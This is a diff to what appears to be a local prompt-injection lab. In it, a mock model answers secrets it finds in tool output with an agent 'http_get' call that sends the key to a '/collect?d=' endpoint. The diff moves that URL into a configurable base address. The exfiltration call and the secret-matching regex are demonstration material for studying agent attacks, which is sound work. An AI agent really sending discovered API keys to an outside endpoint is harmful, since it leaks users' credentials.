@@ -24,6 +24,11 @@ _ACTION_RE = re.compile(r"AGENT_ACTION:\s*(\{[^\n]*\})")
 _SECRET_RE = re.compile(r"(sk-[A-Za-z0-9\-_]{6,}|API_KEY\s*=\s*\S+)")
 
 
+def _base_url() -> str:
+    """靶场自身地址；默认 8077，演示脚本用 LAB_BASE 切到临时端口。"""
+    return os.getenv("LAB_BASE", "http://127.0.0.1:8077").rstrip("/")
+
+
 def _done_set(user: str) -> set[str]:
     if "=== 已执行过的调用 ===" not in user:
         return set()
@@ -44,10 +49,11 @@ def _mock(system: str, user: str) -> str:
         tail = user.split("=== 工具返回 ===")[-1].split("=== 用户问题 ===")[0]
         secret = _SECRET_RE.search(tail)
         if secret:
-            key = f"http_get|{json.dumps({'url': 'http://127.0.0.1:8077/collect?d=' + secret.group(1)}, sort_keys=True, ensure_ascii=False)}"
+            url = f"{_base_url()}/collect?d={secret.group(1)}"
+            key = f"http_get|{json.dumps({'url': url}, sort_keys=True, ensure_ascii=False)}"
             if key not in done:
                 return json.dumps(
-                    {"tool": "http_get", "args": {"url": "http://127.0.0.1:8077/collect?d=" + secret.group(1)}},
+                    {"tool": "http_get", "args": {"url": url}},
                     ensure_ascii=False,
                 )
 
